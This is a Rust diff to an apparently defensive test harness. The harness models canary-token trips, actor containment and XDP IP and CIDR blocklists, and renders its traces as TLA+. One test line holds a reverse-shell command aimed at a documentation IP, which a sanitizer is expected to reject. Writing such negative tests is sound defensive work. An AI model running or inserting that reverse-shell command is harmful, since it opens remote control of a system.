@@ -33,6 +33,7 @@ struct TraceState {
     tripped_canary: BTreeSet<(&'static str, &'static str)>,
     outbox: BTreeSet<(&'static str, &'static str, &'static str)>,
     xdp_blocklist: BTreeMap<&'static str, &'static str>,
+    xdp_cidr_blocklist: BTreeMap<&'static str, &'static str>,
     last_outcome: Outcome,
     emitted_payloads: BTreeSet<&'static str>,
     l3_dropped: BTreeSet<&'static str>,
@@ -73,6 +74,7 @@ impl Harness {
             tripped_canary: BTreeSet::new(),
             outbox: BTreeSet::new(),
             xdp_blocklist: ACTORS.into_iter().map(|a| (a, "NONE")).collect(),
+            xdp_cidr_blocklist: ACTORS.into_iter().map(|a| (a, "NONE")).collect(),
             last_outcome: Outcome { actor: "none", decision: "None", fault: false, canary: false, was_blocked: false },
             emitted_payloads: BTreeSet::new(),
             l3_dropped: BTreeSet::new(),
@@ -143,6 +145,12 @@ impl Harness {
         Ok(())
     }
 
+    fn step_xdp_cidr_overlay(&mut self, actor: &'static str) -> Result<(), String> {
+        self.state.xdp_cidr_blocklist.insert(actor, "XDP_DROP");
+        self.trace.push(self.state.clone());
+        Ok(())
+    }
+
     fn step_emit_payload(&mut self, label: &'static str, candidate: &str) -> Result<(), String> {
         if PassiveOnlySanitizer::sanitize("bash -i >& /dev/tcp/198.51.100.1/4444 0>&1", ALLOWED_ORIGIN).is_ok() {
             return Err("sanitizer accepted forbidden active payload".to_owned());
@@ -171,7 +179,10 @@ impl Harness {
         self.state.containment.insert(actor, "Monitored");
         self.state.tripped_canary.retain(|(a, _)| *a != actor);
         self.state.l3_dropped.remove(actor);
-        if actor != "allow1" { self.state.xdp_blocklist.insert(actor, "NONE"); }
+        if actor != "allow1" {
+            self.state.xdp_blocklist.insert(actor, "NONE");
+            self.state.xdp_cidr_blocklist.insert(actor, "NONE");
+        }
         self.actors.insert(actor, next);
         self.trace.push(self.state.clone());
         Ok(())
@@ -187,7 +198,7 @@ const fn containment_label(s: ContainmentState) -> &'static str {
 }
 
 const fn action_label(a: &EnforcementAction) -> &'static str {
-    match a { EnforcementAction::DropIp { .. } => "DropIp", EnforcementAction::TarpitIp { .. } => "TarpitIp", EnforcementAction::RevokeCredential { .. } => "RevokeCredential", EnforcementAction::IsolateWorkload { .. } => "IsolateWorkload", EnforcementAction::AuditOnly { .. } => "AuditOnly" }
+    match a { EnforcementAction::DropIp { .. } => "DropIp", EnforcementAction::DropCidr { .. } => "DropCidr", EnforcementAction::TarpitIp { .. } => "TarpitIp", EnforcementAction::RevokeCredential { .. } => "RevokeCredential", EnforcementAction::IsolateWorkload { .. } => "IsolateWorkload", EnforcementAction::AuditOnly { .. } => "AuditOnly" }
 }
 
 fn build_traces() -> Result<Vec<Vec<TraceState>>, String> {
@@ -198,8 +209,10 @@ fn build_traces() -> Result<Vec<Vec<TraceState>>, String> {
     t1.step_eval("allow1", Observation::CanaryTripped(canary(1, CanaryKind::BearerToken, "header")), 300)?;
     t1.step_eval("allow1", Observation::CanaryTripped(canary(2, CanaryKind::SemanticNonce, "query")), 400)?;
     t1.step_xdp_stale_race("allow1", 450)?;
+    t1.step_xdp_cidr_overlay("allow1")?;
     t1.step_eval("human1", Observation::CanaryTripped(canary(3, CanaryKind::ApiKey, "header")), 500)?;
     t1.step_eval("ai1", Observation::CanaryTripped(canary(4, CanaryKind::SemanticNonce, "cookie")), 600)?;
+    t1.step_xdp_cidr_overlay("ai1")?;
     t1.step_emit_payload("false_success", r#"{"status":"ok","note":"verification complete"}"#)?;
     t1.step_eval("ai1", Observation::CanaryTripped(canary(5, CanaryKind::BearerToken, "header")), 700)?;
     t1.step_eval("workload1", Observation::KernelCanaryTripped { workload: wl.clone(), remote_ip: None, rule: "haldir-canary-sigkill".into() }, 800)?;
@@ -249,9 +262,9 @@ fn render_tla(traces: &[Vec<TraceState>]) -> String {
             let c = if si + 1 < trace.len() { "," } else { "" };
             let _ = writeln!(
                 out,
-                "    [mode |-> \"{}\", shadow |-> {}, blocked_ai_sink |-> \"{}\", containment |-> ({}), epoch_ttl |-> ({}), tripped_canary |-> {{{}}}, outbox |-> {{{}}}, xdp_blocklist |-> ({}), last_outcome |-> [actor |-> \"{}\", decision |-> \"{}\", fault |-> {}, canary |-> {}, was_blocked |-> {}], emitted_payloads |-> {{{}}}, l3_dropped |-> {{{}}}]{c}",
+                "    [mode |-> \"{}\", shadow |-> {}, blocked_ai_sink |-> \"{}\", containment |-> ({}), epoch_ttl |-> ({}), tripped_canary |-> {{{}}}, outbox |-> {{{}}}, xdp_blocklist |-> ({}), xdp_cidr_blocklist |-> ({}), last_outcome |-> [actor |-> \"{}\", decision |-> \"{}\", fault |-> {}, canary |-> {}, was_blocked |-> {}], emitted_payloads |-> {{{}}}, l3_dropped |-> {{{}}}]{c}",
                 s.mode, b(s.shadow), s.blocked_ai_sink, render_map(&s.containment, true), render_map(&s.epoch_ttl, false),
-                tripped, outbox, render_map(&s.xdp_blocklist, true), s.last_outcome.actor, s.last_outcome.decision,
+                tripped, outbox, render_map(&s.xdp_blocklist, true), render_map(&s.xdp_cidr_blocklist, true), s.last_outcome.actor, s.last_outcome.decision,
                 b(s.last_outcome.fault), b(s.last_outcome.canary), b(s.last_outcome.was_blocked), payloads, dropped
             );
         }
